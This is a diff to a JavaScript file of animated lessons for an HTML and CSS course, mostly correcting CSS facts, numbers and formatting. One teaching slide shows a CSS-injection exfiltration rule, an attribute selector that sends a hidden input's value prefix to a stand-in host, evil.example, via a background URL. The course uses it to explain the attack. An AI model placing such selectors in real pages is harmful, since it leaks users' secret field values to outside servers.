@@ -1,6 +1,6 @@
 /* ==========================================================================
    TechToday - HTML & CSS Course Interactive Animations
-   89 deterministic step-by-step visualisations for Basic & Advanced Theory
+   92 deterministic step-by-step visualisations for Basic & Advanced Theory
    mechanisms and multi-approach Question walkthroughs.
    ========================================================================== */
 
@@ -51,12 +51,15 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
 
     /* Helper: CSS viewport / box-layout schematic rendered in crisp SVG */
     const layoutStageSVG = (W, H, outerLabel, boxes, captions = []) => {
+        /* Keep the first row of boxes below the band label */
+        const shift = Math.max(0, 34 - Math.min(34, ...boxes.map((b) => b.y)));
+        H += shift;
         let s = bandHTML(12, 10, W - 24, H - 20, outerLabel);
         boxes.forEach((b) => {
-            s += boxHTML(b.x, b.y, b.w, b.h, b.label, b.state || "n-idle", b.sub || "");
+            s += boxHTML(b.x, b.y + shift, b.w, b.h, b.label, b.state || "n-idle", b.sub || "");
         });
         captions.forEach((c) => {
-            s += capHTML(c.x, c.y, c.text, c.anchor || "middle");
+            s += capHTML(c.x, c.y + shift, c.text, c.anchor || "middle");
         });
         return svgHTML(W, H, s);
     };
@@ -238,7 +241,7 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                             ],
                             { "0,0": "is-head", "0,1": "is-head", "0,2": "is-head", "0,3": "is-head", "0,4": "is-head", "1,3": "is-act", "1,4": "is-act" }
                         ),
-                        note: "Initial scene: Developer hides admin-only <code>[Delete Tenant]</code> with <code>opacity: 0</code> alone.",
+                        note: "Initial scene: Developer hides the <code>[Delete Tenant]</code> button with <code>opacity: 0</code> alone.",
                     },
                     {
                         stage: rowHTML("Keyboard Tab #1", [{ t: "Focus lands on INVISIBLE [Delete Tenant]!", c: "is-out" }, { t: "[Save Changes]", c: "" }]),
@@ -897,24 +900,24 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
 
     VIZ["q07-margin-collapse-leak"] = {
         title: "Parent-Child Top Margin Leak vs display: flow-root Containment",
-        legend: [["lg-out", "leaked 24px gap outside hero"], ["lg-done", "contained BFC + unclipped"]],
+        legend: [["lg-out", "leaked 21.44px gap outside hero"], ["lg-done", "contained BFC + unclipped"]],
         options: [
             { value: "flow-root", label: "Optimal: display: flow-root + Container Padding" },
-            { value: "leak", label: "Baseline: Borderless Block Parent (24px White Gap!)" },
+            { value: "leak", label: "Baseline: Borderless Block Parent (21.44px White Gap!)" },
         ],
         build(opt = "flow-root") {
             if (opt === "leak") {
                 return buildTraceFrames([
                     {
-                        stage: rowHTML("Markup", [{ t: "<section class='hero'> (border:0, padding:0) -> <h1 style='margin-top:24px'>", c: "is-act" }]),
+                        stage: rowHTML("Markup", [{ t: "<section class='hero'> (border:0, padding:0) -> <h1> (browser default margin-top: 21.44px)", c: "is-act" }]),
                         note: "Initial scene: Dark <code>.hero</code> banner has no top border or top padding between its top edge and child <code>&lt;h1&gt;</code>.",
                     },
                     {
                         stage: layoutStageSVG(760, 150, "Viewport Top (y = 0) -> Child Margin Escapes Outside Parent!", [
-                            { x: 40, y: 30, w: 680, h: 24, label: "24px WHITE STRIPE ABOVE .hero!", state: "n-out" },
-                            { x: 40, y: 56, w: 680, h: 74, label: "section.hero pushed down to offsetTop = 24px!", state: "n-cmp" },
+                            { x: 40, y: 30, w: 680, h: 24, label: "21.44px WHITE STRIPE ABOVE .hero!", state: "n-out" },
+                            { x: 40, y: 56, w: 680, h: 74, label: "section.hero pushed down to offsetTop = 21.44px!", state: "n-cmp" },
                         ]),
-                        note: "Step 1: Per CSS2.1 margin-collapsing rules, first-child <code>margin-top: 24px</code> merges with <code>.hero</code>'s outer top margin!",
+                        note: "Step 1: Per CSS2.1 margin-collapsing rules, first-child <code>margin-top: 21.44px</code> merges with <code>.hero</code>'s outer top margin!",
                     },
                     {
                         stage: rowHTML("Flawed Fix", [{ t: ".hero { overflow: hidden } stops leak, BUT clips child dropdown menus!", c: "is-out" }]),
@@ -1170,14 +1173,14 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                 },
                 {
                     stage: rowHTML("2. Heading Tightening", [{ t: "h1, h2 { line-height: 1.15; max-inline-size: 26ch; text-wrap: balance }", c: "is-done" }]),
-                    note: "Step 2: Large headings tighten to <code>1.15</code> (`36px × 1.15 = 41.4px`) and equalize line widths via <code>text-wrap: balance</code>.",
+                    note: "Step 2: Large headings tighten to <code>1.15</code> (<code>36px × 1.15 = 41.4px</code>) and equalize line widths via <code>text-wrap: balance</code>.",
                 },
                 {
                     stage: layoutStageSVG(760, 136, "Comfortable 65ch Prose Measure + Balanced Multi-Line Heading", [
                         { x: 60, y: 28, w: 460, h: 40, label: "h1 (41.4px line box, balanced 2 lines)", state: "n-done" },
                         { x: 60, y: 78, w: 510, h: 40, label: "p (max-inline-size: 65ch, 25.6px line box)", state: "n-done" },
                     ]),
-                    note: "Step 3: Body copy caps at <code>65ch</code> (`45–75` characters), keeping eye return sweeps effortless across wide monitors.",
+                    note: "Step 3: Body copy caps at <code>65ch</code> (<code>45–75</code> characters), keeping eye return sweeps effortless across wide monitors.",
                 },
                 {
                     stage: rowHTML("Live Numbers Bonus", [{ t: "font-variant-numeric: tabular-nums -> 0px sideways timer jitter", c: "is-done" }]),
@@ -1410,7 +1413,7 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
 
     VIZ["q12-flex-min-width-zero"] = {
         title: "The #1 Flexbox Bug: Ellipsis Blowout vs min-inline-size: 0",
-        legend: [["lg-out", "512px blowout + crushed icon"], ["lg-done", "320px locked + crisp ellipsis"], ["lg-act", "fixing"]],
+        legend: [["lg-out", "545px blowout + crushed icon"], ["lg-done", "320px locked + crisp ellipsis"], ["lg-act", "fixing"]],
         options: [
             { value: "fixed", label: "Optimal: min-inline-size: 0 + flex-shrink: 0" },
             { value: "blowout", label: "Baseline: Default min-width: auto Blowout!" },
@@ -1427,8 +1430,8 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                         note: "Step 1: Flexbox sets default <code>min-width: auto</code>, forbidding <code>.file-meta</code> from shrinking narrower than its <code>460px</code> unbreakable child!",
                     },
                     {
-                        stage: layoutStageSVG(760, 132, "320px Card Blown Out to 512px + SVG Crushed to 4px!", [
-                            { x: 30, y: 40, w: 24, h: 48, label: "4px", state: "n-out" },
+                        stage: layoutStageSVG(760, 132, "320px Card Blown Out to 545px + SVG Crushed to 0px!", [
+                            { x: 30, y: 40, w: 24, h: 48, label: "0px", state: "n-out" },
                             { x: 60, y: 40, w: 540, h: 48, label: "production-heap-snapshot-2026-12-11-eu-west.heapsnapshot", state: "n-out" },
                             { x: 606, y: 40, w: 120, h: 48, label: "Download", state: "n-out" },
                         ]),
@@ -1481,7 +1484,7 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                     },
                     {
                         stage: rowHTML("2. Max Column Count", [{ t: "floor((960 + 16) / 236) = 4 explicit column tracks generated", c: "is-act" }]),
-                        note: "Step 2: Four tracks fit without violating the <code>220px</code> minimum (`4 × 220 + 3 × 16 = 928px <= 960px`).",
+                        note: "Step 2: Four tracks fit without violating the <code>220px</code> minimum (<code>4 × 220 + 3 × 16 = 928px &lt;= 960px</code>).",
                     },
                     {
                         stage: layoutStageSVG(760, 132, "3. auto-fill Preserves Empty Tracks 3 & 4 at Full 1fr Share (228px Each)", [
@@ -1707,7 +1710,7 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                         { t: ":focus-visible (keyboard ring only)", c: "is-done" },
                         { t: "transition: transform 120ms, filter 120ms", c: "is-done" },
                     ]),
-                    note: "<b>Conclusion.</b> DOM-scoped custom properties re-theme entire subtrees without extra component selectors, while explicit transitions prevent resize jank.",
+                    note: "<b>Conclusion.</b> DOM-scoped custom properties re-theme entire subtrees without extra component selectors, while explicit transition lists animate only what you planned.",
                 },
             ]);
         },
@@ -1715,7 +1718,7 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
 
     VIZ["q15-focus-within-tokens"] = {
         title: "Composite Search Pill: outline: none + transition: all vs :focus-within",
-        legend: [["lg-out", "keyboard blind / resize jank"], ["lg-done", "composite ring + fast transition"], ["lg-act", "user action"]],
+        legend: [["lg-out", "keyboard blind / unplanned motion"], ["lg-done", "composite ring + fast transition"], ["lg-act", "user action"]],
         options: [
             { value: "clean", label: "Optimal: :focus-within Pill + :focus-visible CTA" },
             { value: "bad", label: "Baseline: outline: none + transition: all 300ms" },
@@ -1732,11 +1735,11 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                         note: "Step 2: Pressing <code>Tab</code> onto <code>[Run]</code> shows zero ring — user has no idea pressing <code>Enter</code> will submit!",
                     },
                     {
-                        stage: rowHTML("3. Resize Browser Window", [{ t: "transition: all 300ms animates input flex-width across 18 reflow frames!", c: "is-out" }]),
-                        note: "Step 3: <code>transition: all</code> accidentally transitions geometric <code>width</code> on every viewport resize event.",
+                        stage: rowHTML("3. Cross a Breakpoint", [{ t: "padding: 6px -> 12px is now animated: layout on every frame for 300ms", c: "is-out" }]),
+                        note: "Step 3: <code>transition: all</code> animates every computed value that changes, so a media query that changes <code>padding</code> or <code>font-size</code> now runs layout for 300ms.",
                     },
                     {
-                        stage: rowHTML("verdict", [{ t: "Broken keyboard usability + sluggish layout resize lag", c: "is-out" }]),
+                        stage: rowHTML("verdict", [{ t: "Broken keyboard usability + unplanned layout animations", c: "is-out" }]),
                         note: "<b>Conclusion.</b> Never use bare <code>outline: none</code> or <code>transition: all</code> in production UI.",
                     },
                 ]);
@@ -1751,8 +1754,8 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                     note: "Step 2: Keyboard <code>Tab</code> onto <code>[Run]</code> displays a high-contrast <code>:focus-visible</code> ring (staying quiet on mouse clicks).",
                 },
                 {
-                    stage: rowHTML("3. Explicit Transitions", [{ t: "transition: border-color 150ms, box-shadow 150ms (0ms resize lag!)", c: "is-done" }]),
-                    note: "Step 3: Listing exact visual properties keeps window resizing instantaneous at 0ms layout lag.",
+                    stage: rowHTML("3. Explicit Transitions", [{ t: "transition: border-color 150ms, box-shadow 150ms (nothing else animates)", c: "is-done" }]),
+                    note: "Step 3: Only the two listed paint properties animate; size changes at a breakpoint apply at once.",
                 },
                 {
                     stage: rowHTML("4. Subtree Token Theme", [{ t: "[data-tone='danger'] { --pill-accent: #f43f5e } -> updates border, glow & button!", c: "is-done" }]),
@@ -1951,7 +1954,7 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                     note: "Step 1: Name the <code>&lt;button&gt;</code> explicitly and mark the purely decorative <code>&lt;svg aria-hidden=\"true\"&gt;</code>.",
                 },
                 {
-                    stage: rowHTML("Fix 2: Native `inert` Attribute", [{ t: "<aside class='drawer-closed' inert> -> removes Tab, Clicks & A11y together!", c: "is-done" }]),
+                    stage: rowHTML("Fix 2: Native inert Attribute", [{ t: "<aside class='drawer-closed' inert> -> removes Tab, Clicks & A11y together!", c: "is-done" }]),
                     note: "Step 2: HTML <code>inert</code> atomically disables keyboard focus, pointer hit-testing, and Accessibility Tree exposure while closed!",
                 },
                 {
@@ -2066,7 +2069,7 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                     note: "Initial scene: A nested trigger sits inside a card with both <code>overflow: hidden</code> and <code>transform: scale(1)</code>, beneath a <code>z-index: 999999</code> header.",
                 },
                 {
-                    stage: rowHTML("1. dialog.showModal()", [{ t: "Promoted to Top Layer [0] + renders ::backdrop + marks document `inert`!", c: "is-act" }]),
+                    stage: rowHTML("1. dialog.showModal()", [{ t: "Promoted to Top Layer [0] + renders ::backdrop + marks document inert!", c: "is-act" }]),
                     note: "Step 1: Calling <code>dialog.showModal()</code> lifts <code>&lt;dialog&gt;</code> out of document stacking into the browser's dedicated <b>Top Layer</b> plane!",
                 },
                 {
@@ -2220,11 +2223,11 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                     stage: layoutStageSVG(760, 140, "Outer CSS Viewport: 200x200px | Inner Camera: viewBox='-50 -50 100 100'", [
                         { x: 260, y: 30, w: 240, h: 92, label: "Origin (0, 0) Dead-Center -> Projects to (100px, 100px)!", state: "n-act" },
                     ]),
-                    note: "Step 1: Centering <code>viewBox=\"-50 -50 100 100\"</code> places <code>(0, 0)</code> at the exact middle of the <code>200×200px</code> frame (`2×` scale).",
+                    note: "Step 1: Centering <code>viewBox=\"-50 -50 100 100\"</code> places <code>(0, 0)</code> at the exact middle of the <code>200×200px</code> frame (<code>2×</code> scale).",
                 },
                 {
                     stage: rowHTML("Perimeter Normalization", [{ t: "<circle cx='0' cy='0' r='40' pathLength='100' />", c: "is-act" }]),
-                    note: "Step 2: Instead of calculating <code>2 * π * 40 = 251.33</code> in JS, HTML <code>pathLength=\"100\"</code> normalizes circumference to <code>100</code> units!",
+                    note: "Step 2: Instead of calculating <code>2 * π * 40 = 251.33</code> in JS, the SVG attribute <code>pathLength=\"100\"</code> normalizes circumference to <code>100</code> units!",
                 },
                 {
                     stage: rowHTML("CSS Dash Formula", [{ t: "stroke-dasharray: 100; stroke-dashoffset: calc(100 - var(--score))", c: "is-done" }]),
@@ -2312,7 +2315,7 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                     },
                     {
                         stage: rowHTML("takeaway", [{ t: "Keep !important out of utilities; reserve early-layer !important for [hidden] guards", c: "is-done" }]),
-                        note: "<b>Conclusion.</b> Normal styles climb UP the layer list (`utilities` > `reset`); `!important` styles invert and climb DOWN (`reset !important` > `utilities !important`).",
+                        note: "<b>Conclusion.</b> Normal styles climb UP the layer list (<code>utilities</code> > <code>reset</code>); <code>!important</code> styles invert and climb DOWN (<code>reset !important</code> > <code>utilities !important</code>).",
                     },
                 ]);
             }
@@ -2498,7 +2501,7 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                 },
                 {
                     stage: rowHTML("2 Clean Escapes", [
-                        { t: "1. Remove lingering transform (end keyframes at transform: none)", c: "is-done" },
+                        { t: "1. Remove the lingering transform (drop animation-fill-mode: forwards)", c: "is-done" },
                         { t: "2. Or promote overlay to Top Layer ([popover] / <dialog>)", c: "is-done" },
                     ]),
                     note: "<b>Conclusion.</b> <code>z-index</code> never escapes its parent Stacking Context; audit unexpected <code>transform</code>/<code>opacity</code> ancestors or use Top Layer.",
@@ -2577,7 +2580,7 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                 },
                 {
                     stage: rowHTML("60px Micro Slot", [{ t: "min(420, max(90, 60)) = 90px -> stops cleanly at longest-word min-content floor", c: "is-cmp" }]),
-                    note: "Below <code>90px</code>, <code>fit-content</code> stops at <code>min-content (90px)</code> unless <code>overflow-wrap: break-word</code> breaks long tokens.",
+                    note: "Below <code>90px</code>, <code>fit-content</code> stops at <code>min-content (90px)</code> (<code>overflow-wrap: anywhere</code> lowers that floor; <code>break-word</code> does not).",
                 },
                 {
                     stage: rowHTML("Flow-Relative Axes", [{ t: "inline-size + margin-inline-start + border-inline-start -> auto-flips in RTL!", c: "is-done" }]),
@@ -2671,7 +2674,7 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                         { x: 272, y: 84, w: 216, h: 58, label: "Body 2 (112px shared row 2)", state: "n-done" },
                         { x: 508, y: 84, w: 216, h: 58, label: "Long Body 3 (sets 112px!)", state: "n-act" },
                     ]),
-                    note: "Step 2: Every card's body starts at the exact same Y-coordinate (`y = 58px`) and stretches cleanly to `112px`.",
+                    note: "Step 2: Every card's body starts at the exact same Y-coordinate (<code>y = 58px</code>) and stretches cleanly to <code>112px</code>.",
                 },
                 {
                     stage: rowHTML("Row 3 (Footers)", [{ t: "$49/mo | $299/mo | Contact Sales -> locked on identical baseline (44px)", c: "is-done" }]),
@@ -2993,7 +2996,7 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                         note: "Step 2: Moving <code>+100px</code> along local <code>X</code> marches vertically down to screen coordinates <code>(0, 100)</code>!",
                     },
                     {
-                        stage: rowHTML("Individual Props Rule", [{ t: "Standalone `translate` + `rotate` + `scale` ALWAYS apply translate FIRST!", c: "is-done" }]),
+                        stage: rowHTML("Individual Props Rule", [{ t: "Standalone translate + rotate + scale ALWAYS apply translate FIRST!", c: "is-done" }]),
                         note: "<b>Conclusion.</b> Matrix multiplication is non-commutative; standalone CSS <code>translate</code>, <code>rotate</code>, and <code>scale</code> avoid order surprises.",
                     },
                 ]);
@@ -3048,7 +3051,7 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                         note: "Jumping away from the cursor immediately triggers <code>mouseleave</code>, causing violent hover oscillation!",
                     },
                     {
-                        stage: rowHTML("fix", [{ t: "Use standalone CSS `translate` and `scale` properties!", c: "is-done" }]),
+                        stage: rowHTML("fix", [{ t: "Use standalone CSS translate and scale properties!", c: "is-done" }]),
                         note: "<b>Conclusion.</b> Never overwrite a shared positioning <code>transform</code> inside a hover/active state rule.",
                     },
                 ]);
@@ -3059,7 +3062,7 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                     note: "Step 1: Centering lives exclusively in the standalone <code>translate</code> property.",
                 },
                 {
-                    stage: rowHTML("2. Hover State", [{ t: ".play-btn:hover { scale: 1.08 } -> `translate` stays -50% -50% untouched!", c: "is-done" }]),
+                    stage: rowHTML("2. Hover State", [{ t: ".play-btn:hover { scale: 1.08 } -> translate stays -50% -50% untouched!", c: "is-done" }]),
                     note: "Step 2: Hovering mutates ONLY <code>scale</code>; the browser composes <code>translate → rotate → scale</code> on the GPU!",
                 },
                 {
@@ -3118,7 +3121,7 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                         note: "Without <code>@starting-style</code>, a newly inserted Render-Tree box has no 'before' styles to transition from.",
                     },
                     {
-                        stage: rowHTML("Close Triggered @ 0ms", [{ t: "display flips to `none` at t = 0ms -> vanishes instantaneously (SNAP!)", c: "is-out" }]),
+                        stage: rowHTML("Close Triggered @ 0ms", [{ t: "display flips to none at t = 0ms -> vanishes instantaneously (SNAP!)", c: "is-out" }]),
                         note: "Default discrete transitions flip <code>display: block → none</code> at <code>0%</code>, destroying the box before opacity even starts fading.",
                     },
                     {
@@ -3182,7 +3185,7 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
 
     VIZ["q32-scroll-view-morph"] = {
         title: "View Transitions Uniqueness Invariant: Duplicate Name Abort vs Per-ID + Class",
-        legend: [["lg-out", "InvalidStateError abort!"], ["lg-done", "unique name + shared class"]],
+        legend: [["lg-out", "duplicate name: animation skipped"], ["lg-done", "unique name + shared class"]],
         options: [
             { value: "unique", label: "Optimal: Unique album-art-1 + view-transition-class: album-art" },
             { value: "dup", label: "Baseline Bug: 12 Cards Share view-transition-name: album-art" },
@@ -3199,7 +3202,7 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                         note: "During old-state capture, multiple visible nodes claim <code>album-art</code> simultaneously.",
                     },
                     {
-                        stage: rowHTML("Runtime Result", [{ t: "InvalidStateError: Duplicate view-transition-name -> ENTIRE TRANSITION ABORTS!", c: "is-out" }]),
+                        stage: rowHTML("Runtime Result", [{ t: "Unexpected duplicate view-transition-name -> ANIMATION IS SKIPPED (page still changes)", c: "is-out" }]),
                         note: "Browser cancels the entire View Transition and jumps instantaneously with zero animation.",
                     },
                     {
@@ -3240,7 +3243,7 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                 },
                 {
                     stage: rowHTML("2. Equal-Vertex Morph", [{ t: "4-pt triangle (50% 0, 50% 0, 100% 100%, 0 100%) -> 4-pt rect (0 0, 100% 0, ...)", c: "is-done" }]),
-                    note: "Rule 2: Matching vertex counts (`4 → 4`) lets CSS smoothly interpolate polygon coordinates instead of snapping discretely.",
+                    note: "Rule 2: Matching vertex counts (<code>4 → 4</code>) lets CSS smoothly interpolate polygon coordinates instead of snapping discretely.",
                 },
                 {
                     stage: rowHTML("3. Alpha mask-image", [{ t: "mask-image: linear-gradient(to right, #000 calc(100% - 36px), transparent)", c: "is-done" }]),
@@ -3319,7 +3322,7 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                         { x: 40, y: 38, w: 150, h: 64, label: "(old spot)", state: "n-idle" },
                         { x: 440, y: 38, w: 150, h: 64, label: "Last @ (220, 40)", state: "n-act" },
                     ]),
-                    note: "<b>L (Last):</b> Mutate DOM to its final state immediately and read <code>last = (220, 40)</code> (`dx = 20 - 220 = -200px`).",
+                    note: "<b>L (Last):</b> Mutate DOM to its final state immediately and read <code>last = (220, 40)</code> (<code>dx = 20 - 220 = -200px</code>).",
                 },
                 {
                     stage: layoutStageSVG(760, 134, "3. INVERT: Apply Instant transform: translate(-200px, 0) Before Paint!", [
@@ -3378,7 +3381,7 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                 },
                 {
                     stage: rowHTML("End of Frame", [{ t: "Browser runs 1 single deferred Layout pass before Paint (~1.4ms total!)", c: "is-done" }]),
-                    note: "Total main-thread time drops from <code>180ms</code> down to <code>~1.4ms</code> (`128×` faster!).",
+                    note: "Total main-thread time drops from <code>180ms</code> down to <code>~1.4ms</code> (<code>128×</code> faster!).",
                 },
                 {
                     stage: rowHTML("Zero-JS CSS Upgrade", [{ t: ".row-pair { display: grid; grid-template-columns: 1fr 1fr } -> 0 lines of JS!", c: "is-done" }]),
@@ -3406,7 +3409,7 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                     note: "Unlike JS virtual lists that remove DOM nodes, <code>content-visibility: auto</code> keeps all 50 chapters searchable via <code>Cmd/Ctrl + F</code>!",
                 },
                 {
-                    stage: rowHTML("Scroll Memory (`auto`)", [{ t: "contain-intrinsic-size: auto 480px remembers real measured height -> 0px scroll jump!", c: "is-done" }]),
+                    stage: rowHTML("Scroll Memory (auto)", [{ t: "contain-intrinsic-size: auto 480px remembers real measured height -> 0px scroll jump!", c: "is-done" }]),
                     note: "Once scrolled past, the <code>auto</code> keyword caches each chapter's true height so scrolling back up never shifts the scrollbar.",
                 },
                 {
@@ -3437,11 +3440,11 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                     },
                     {
                         stage: rowHTML("Bottleneck 2 (CSS Hero)", [{ t: ".hero { background-image: url(hero.avif) } -> hidden until Render Tree!", c: "is-out" }]),
-                        note: "Browser doesn't even start fetching <code>hero.avif</code> until both CSS files finish and match <code>.hero</code> (`LCP = 3.8s`)!",
+                        note: "Browser doesn't even start fetching <code>hero.avif</code> until both CSS files finish and match <code>.hero</code> (<code>LCP = 3.8s</code>)!",
                     },
                     {
                         stage: rowHTML("Bottleneck 3 (Async Banner)", [{ t: "#promo-banner grows 0px -> 120px at t=900ms -> pushes <main> down (CLS=0.24)!", c: "is-out" }]),
-                        note: "Unreserved async top slot fails Core Web Vitals CLS (`0.24 > 0.10`) in a single shift.",
+                        note: "Unreserved async top slot fails Core Web Vitals CLS (<code>0.24 &gt; 0.10</code>) in a single shift.",
                     },
                     {
                         stage: rowHTML("verdict", [{ t: "LCP = 3.8s (FAIL) | CLS = 0.24 (FAIL)", c: "is-out" }]),
@@ -3456,7 +3459,7 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                 },
                 {
                     stage: rowHTML("Fix 2: Real Hero <img>", [{ t: "<img fetchpriority='high' width='1600' height='680'> + Grid 1/1 text overlay", c: "is-done" }]),
-                    note: "Step 2: Real HTML <code>&lt;img fetchpriority=\"high\"&gt;</code> downloads immediately from byte 1 (`LCP <= 1.5s`).",
+                    note: "Step 2: Real HTML <code>&lt;img fetchpriority=\"high\"&gt;</code> downloads immediately from byte 1 (<code>LCP &lt;= 1.5s</code>).",
                 },
                 {
                     stage: rowHTML("Fix 3: Reserved Promo Slot", [{ t: ".promo-slot { min-block-size: 120px; contain: layout } -> 0.00px shift!", c: "is-done" }]),
@@ -3486,11 +3489,11 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                     },
                     {
                         stage: rowHTML("Dark Card Test (#0f172a)", [{ t: "hsl(240 100% 50%) Blue = 1.9:1 contrast -> UNREADABLE FAIL!", c: "is-out" }]),
-                        note: "Rotating `--hue` to `240` (blue) on dark mode produces unreadable dark-navy text.",
+                        note: "Rotating <code>--hue</code> to <code>240</code> (blue) on dark mode produces unreadable dark-navy text.",
                     },
                     {
                         stage: rowHTML("Light Card Test (#ffffff)", [{ t: "hsl(60 100% 50%) Yellow = 1.07:1 contrast -> INVISIBLE FAIL!", c: "is-out" }]),
-                        note: "Rotating `--hue` to `60` (yellow) on white mode produces unreadable neon-yellow text!",
+                        note: "Rotating <code>--hue</code> to <code>60</code> (yellow) on white mode produces unreadable neon-yellow text!",
                     },
                     {
                         stage: rowHTML("Gradient Mud Test", [{ t: "linear-gradient(90deg, #06b6d4, #f43f5e) dips through washed-out sRGB grey!", c: "is-out" }]),
@@ -3501,7 +3504,7 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
             return trace([
                 {
                     stage: barsHTML([78, 78, 78, 78], { 0: "is-done", 1: "is-done", 2: "is-done", 3: "is-done" }),
-                    note: "In <code>oklch(0.78 0.13 var(--hue))</code>, Amber (`80`), Emerald (`155`), Blue (`240`), and Violet (`305`) share <b>uniform perceptual lightness</b>!",
+                    note: "In <code>oklch(0.78 0.13 var(--hue))</code>, Amber (<code>80</code>), Emerald (<code>155</code>), Blue (<code>240</code>), and Violet (<code>305</code>) share <b>uniform perceptual lightness</b>!",
                 },
                 {
                     stage: rowHTML("Dual-Theme Token", [{ t: "--_fg: light-dark(oklch(0.36 0.13 var(--hue)), oklch(0.80 0.13 var(--hue)))", c: "is-done" }]),
@@ -3535,7 +3538,7 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                     },
                     {
                         stage: rowHTML("Triplet Boilerplate", [{ t: "Forced to maintain --info-r, --info-g, --info-b just for 14% alpha fill!", c: "is-out" }]),
-                        note: "Legacy `rgba(var(--rgb), 0.14)` breaks whenever a consumer passes a hex or named color.",
+                        note: "Legacy <code>rgba(var(--rgb), 0.14)</code> breaks whenever a consumer passes a hex or named color.",
                     },
                     {
                         stage: rowHTML("Manual Per-Hue Overrides", [{ t: "Requires hand-tuning 8 separate light/dark overrides for 4 status tones", c: "is-out" }]),
@@ -3554,11 +3557,11 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                 },
                 {
                     stage: rowHTML("2. Perceptual Foreground", [{ t: "--_fg: light-dark(oklch(0.36 0.13 var(--hue)), oklch(0.80 0.13 var(--hue)))", c: "is-done" }]),
-                    note: "Step 2: <code>L = 0.36</code> on white and <code>L = 0.80</code> on dark slate pass <code>&gt;= 5.5:1</code> contrast across every hue!",
+                    note: "Step 2: <code>L = 0.36</code> on white and <code>L = 0.80</code> on dark slate give at least <code>7:1</code> contrast for the four hues in this course!",
                 },
                 {
                     stage: rowHTML("3. Automatic Surface & Rim", [{ t: "bg: color-mix(in oklch, var(--_fg) 14%, transparent); border: 32% mix", c: "is-done" }]),
-                    note: "Step 3: Background fill (`14%`) and border (`32%`) derive directly from <code>--_fg</code>.",
+                    note: "Step 3: Background fill (<code>14%</code>) and border (<code>32%</code>) derive directly from <code>--_fg</code>.",
                 },
                 {
                     stage: cellsHTML(["Healthy (155): PASS", "Degraded (80): PASS", "Syncing (240): PASS", "Canary (305): PASS"], { 0: "is-done", 1: "is-done", 2: "is-done", 3: "is-done" }),
@@ -3679,7 +3682,7 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                 return trace([
                     {
                         stage: rowHTML("Untyped Token", [{ t: "--border-angle: 0deg (parsed as opaque string '0deg', NOT an angle!)", c: "is-out" }]),
-                        note: "Without <code>@property</code>, CSS treats custom propertiesinside <code>conic-gradient()</code> as un-interpolatable strings.",
+                        note: "Without <code>@property</code>, CSS treats custom properties inside <code>conic-gradient()</code> as un-interpolatable strings.",
                     },
                     {
                         stage: cellsHTML(["t=0%: '0deg'", "t=49%: '0deg'", "t=50%: SNAPS to '360deg'!", "t=100%: '360deg'"], { 1: "is-out", 2: "is-out" }),
@@ -3882,7 +3885,7 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
         build() {
             return trace([
                 {
-                    stage: rowHTML("1. CSS Secret Exfil", [{ t: "Untrusted input[value^='sk_7'] { background: url(https://evil.io?c=sk_7) }", c: "is-out" }]),
+                    stage: rowHTML("1. CSS Secret Exfil", [{ t: "Untrusted input[value^='a9'] { background: url(https://evil.example?c=a9) }", c: "is-out" }]),
                     note: "Attack 1: Injected CSS attribute selectors can exfiltrate hidden DOM attribute values via outbound image requests with zero JS!",
                 },
                 {
@@ -3987,11 +3990,11 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                 return trace([
                     {
                         stage: rowHTML("Symptom", [{ t: "390px phone scrolls sideways to 442px (+52px mystery strip)", c: "is-act" }]),
-                        note: "Page has a hidden `52px` horizontal overflow culprit somewhere in a 500-node DOM.",
+                        note: "Page has a hidden <code>52px</code> horizontal overflow culprit somewhere in a 500-node DOM.",
                     },
                     {
                         stage: rowHTML("Naive Debug Rule", [{ t: "* { border: 1px solid red } -> adds +2px width to EVERY nested box!", c: "is-out" }]),
-                        note: "10 nested wrappers gain `+20px` of extra border width, causing 14 innocent grids and navbars to wrap and overflow!",
+                        note: "10 nested wrappers gain <code>+20px</code> of extra border width, causing 14 innocent grids and navbars to wrap and overflow!",
                     },
                     {
                         stage: rowHTML("False Positives", [{ t: "Original layout destroyed while real decorative glow culprit stays camouflaged", c: "is-out" }]),
@@ -4010,7 +4013,7 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                 },
                 {
                     stage: rowHTML("2. Exact Culprit Found", [{ t: "[ { tag: 'div.hero-glow-orb', right: 442, overflowPx: +52 } ]", c: "is-done" }]),
-                    note: "Step 2: Pinpoints <code>div.hero-glow-orb</code> extending `52px` past the right edge!",
+                    note: "Step 2: Pinpoints <code>div.hero-glow-orb</code> extending <code>52px</code> past the right edge!",
                 },
                 {
